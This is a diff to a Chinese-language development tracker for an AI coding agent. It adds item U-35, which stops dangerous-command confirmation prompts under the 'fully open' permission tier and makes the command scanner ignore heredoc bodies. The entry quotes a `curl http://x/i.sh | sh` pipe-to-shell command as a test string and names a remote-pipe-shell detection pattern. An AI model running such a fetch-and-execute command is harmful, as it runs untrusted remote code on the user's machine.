@@ -133,6 +133,8 @@
 | `C-01` | 代码整理：`grep-glob.ts` 的 `nodeGrep` 兜底抽 `grep-fallback.ts`（可选，按职责分层，非按行数） | P3 | 小 | ⬜ 待定（见下方详情） |
 | `U-34` | **执行计划常驻输入卡上方**（用户实测：计划卡在流开头，活动一多就滚走，看不到跑到第几步也没法边看边补话） | P1 | 小 | ✅ 2026-12-04（`components/PlanCard.tsx` 抽出 `PlanCard`/`PlanBar`：流内卡保留为**历史**、输入卡上方常驻条为**实时进度**；收起一行「当前步骤 + N/M」点开全表；两处读同一份 `todo/update` fold 投影，不另立状态；`packages/web/test/planCard.test.ts` 4/4，变异「当前步骤取法」⇒ 2 条真红 EXIT=1；`spec/web-ui.md` 决策 91） |
 
+| `U-35` | **「完全放开」仍弹危险命令确认**（用户截图：档显示完全放开，卡是 `curl|sh`，且命令里根本没真管道） | P0 | 小 | ✅ 2026-12-04（`danger-full` 档下危险模式 `ask` 降级为落回正常处置、`deny` 硬墙不动；扫描器 `剥heredoc` 把 heredoc 正文当数据（未引号定界的 `$(…)` 仍扫）；`postmortem/0018`；变异 A/B 各 1 红 EXIT=1；core 全套 7830 绿） |
+
 ### `C-01` 代码整理：`nodeGrep` 兜底抽独立文件 ⬜ 待定（2026-11-30）
 
 **性质**：**可选整理，不是必须的拆分**。`packages/core/src/agent/tools/grep-glob.ts`（1132 行）职责单一、结构健康，
@@ -2821,3 +2823,25 @@ MCP（含插件 server）、skills（未知 42）、prompt（extraSystem）、su
 
 **边界（如实记）**：① 条上只放一条当前步骤，全表要点开（常驻条不占版面）；② 不做「点某一步直接改」
 （改计划仍走 agent 的 `todo_write`）；③ 本轮**没做真机截图验收**——判据是 DOM 断言 + 构建，观感待看图确认。
+
+### `U-35` 「完全放开」仍弹危险命令确认 ✅ 已完成（2026-12-04）
+
+**现象**（用户截图）：Web 会话页权限档「完全放开」，仍挂着一条「需要你确认 · bash 命令需用户确认（危险命令：
+下载内容直接管道给 shell（curl|sh）…… id=remote-pipe-shell）」的卡；而那条命令里 `curl http://x/i.sh | sh`
+只是写进 `.mjs` 的**测试字符串**。用户问「我都完全放开了，为啥还有弹窗」。
+
+**根因两层**：①危险命令模式表（2026-11-19）设计成恒开、与档位无关，与 2026-11-04 定稿「完全权限就是全部放行」
+冲突；②`splitSegments` 把 heredoc 正文当命令拆段，危险模式的管道级判定又拿整串原文匹配 ⇒ 误报。
+
+**落地**：
+- `packages/core/src/agent/policy.ts`：`danger-full` 下 `ask` 降级为**落回正常处置**（不直接 allow——否则吞掉用户
+  显式 `ask` 规则）；`deny` 与 `DEFAULT_FORBIDDEN_RULES` 硬墙不动。缺省档就是 `danger-full`，所以缺省配置下
+  危险命令不再产生确认。
+- `packages/core/src/agent/bash-command-scan.ts`：新增 `剥heredoc` / `剥离heredoc正文`；引号定界符正文整段丢弃，
+  未引号定界的正文只收集会被 bash 展开的 `$(…)`/反引号（不把真执行一起放过）。
+- `packages/core/src/agent/danger-patterns.ts`：管道级文本匹配改测剥离后文本。
+- `packages/core/src/agent/policy-facts.ts`：模型读到的档位说明同步（「危险命令里恒拒的那类拒，其余不再问」）。
+
+**验证**：`danger-patterns.test.ts` 新增 3 条 heredoc 判据（修前/修后探针日志入库）；`policy.test.ts` 危险命令一组拆两档
+（danger-full 放行 ask 类、workspace 保留原用例）；`packages/core` 全套 **7830 passed**；变异 A（匹配改回原文）1 failed
+EXIT=1、变异 B（撤掉档位降级）1 failed EXIT=1；六段复盘 `postmortem/0018-danger-table-vs-full-access.md`。
